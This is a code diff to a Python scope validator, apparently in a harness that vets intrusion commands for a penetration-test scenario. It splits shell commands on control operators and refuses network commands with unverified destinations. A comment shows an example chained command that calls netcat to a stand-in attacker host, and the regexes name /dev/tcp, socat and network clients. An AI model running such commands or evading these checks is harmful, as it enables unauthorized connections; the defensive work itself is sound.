@@ -306,17 +306,98 @@ def _intrusion_scope_violation(
                     f"Phase 5 command {field} contains an IPv6 destination outside the authorized IPv4 CIDRs.",
                 )
 
-        # Network-capable commands without an explicit in-scope literal can
-        # derive a destination from a route, hostname, or shell variable. The
-        # harness cannot authorize that destination, so fail closed. Local
-        # inspection commands (ip route, ip neigh, cat, id, etc.) remain free.
-        if (_INTRUSION_NETWORK_COMMAND_RE.search(uncommented) and not candidates
-                and not _static_local_inspection(uncommented)):
-            return refusal(
-                "intrusion_command_destination_unverifiable",
-                field,
-                f"Phase 5 command {field} has a network action without an explicit in-scope destination.",
-            )
+        # Split shell commands on unquoted control operators (; && || | \n) so
+        # one in-scope IP in an earlier segment (e.g. `echo 192.168.100.1; nc evil.com 4444`)
+        # cannot authorize a separate network command, while keeping quoted regexes like
+        # `grep -iE '^mysql|curl'` intact as data.
+        def _split_unquoted_segments(cmd_text: str) -> list[str]:
+            parts: list[str] = []
+            buf: list[str] = []
+            quote: str | None = None
+            i = 0
+            n = len(cmd_text)
+            while i < n:
+                ch = cmd_text[i]
+                if quote is not None:
+                    buf.append(ch)
+                    if ch == "\\" and quote == '"' and i + 1 < n:
+                        i += 1
+                        buf.append(cmd_text[i])
+                    elif ch == quote:
+                        quote = None
+                    i += 1
+                    continue
+                if ch in ("'", '"'):
+                    quote = ch
+                    buf.append(ch)
+                    i += 1
+                    continue
+                if ch == "\\" and i + 1 < n:
+                    buf.append(ch)
+                    buf.append(cmd_text[i + 1])
+                    i += 2
+                    continue
+                if cmd_text[i:i + 2] in ("&&", "||"):
+                    seg = "".join(buf).strip()
+                    if seg:
+                        parts.append(seg)
+                    buf = []
+                    i += 2
+                    continue
+                if ch in (";", "|", "\n"):
+                    seg = "".join(buf).strip()
+                    if seg:
+                        parts.append(seg)
+                    buf = []
+                    i += 1
+                    continue
+                buf.append(ch)
+                i += 1
+            tail = "".join(buf).strip()
+            if tail:
+                parts.append(tail)
+            return parts
+
+        if not _static_local_inspection(uncommented):
+            segments = _split_unquoted_segments(uncommented)
+            for seg in segments:
+                if not _INTRUSION_NETWORK_COMMAND_RE.search(seg) and not re.search(
+                    r"(?:/dev/(?:tcp|udp)/|\bsocat\b)", seg, re.IGNORECASE
+                ):
+                    continue
+                if _static_local_inspection(seg):
+                    continue
+                seg_candidates = _intrusion_scope_candidates(seg)
+                if not seg_candidates:
+                    return refusal(
+                        "intrusion_command_destination_unverifiable",
+                        field,
+                        f"Phase 5 command {field} has a network action without an explicit in-scope destination.",
+                    )
+                if re.search(r"[$`]", seg):
+                    return refusal(
+                        "intrusion_command_destination_unverifiable",
+                        field,
+                        f"Phase 5 command {field} uses variable/command expansion inside a network command.",
+                    )
+                if re.search(r"\b0x[0-9a-fA-F]{6,8}\b|(?<!\.)\b\d{8,10}\b(?!\.)", seg):
+                    return refusal(
+                        "intrusion_command_destination_unverifiable",
+                        field,
+                        f"Phase 5 command {field} contains a non-canonical numeric IP literal.",
+                    )
+                # Bare non-IPv4 hostname after network client invocation (e.g. `nc evil.com 4444`)
+                if re.search(
+                    r"\b(?:nc|ncat|netcat|ping|curl|wget|ssh|scp|ftp|telnet|dig|nslookup|socat|nmap)\b"
+                    r"(?:\s+-[A-Za-z0-9=._/-]+)*\s+(?:[A-Za-z][A-Za-z0-9-]*\.[A-Za-z]{2,})\b",
+                    seg,
+                    re.IGNORECASE,
+                ):
+                    return refusal(
+                        "intrusion_command_hostname_unverifiable",
+                        field,
+                        f"Phase 5 command {field} contains a hostname destination that is not scenario-authorized.",
+                    )
 
         # Explicit hostnames in URI/user@host syntax bypass an IPv4-only
         # literal check; reject them even if another allowed IP appears in the
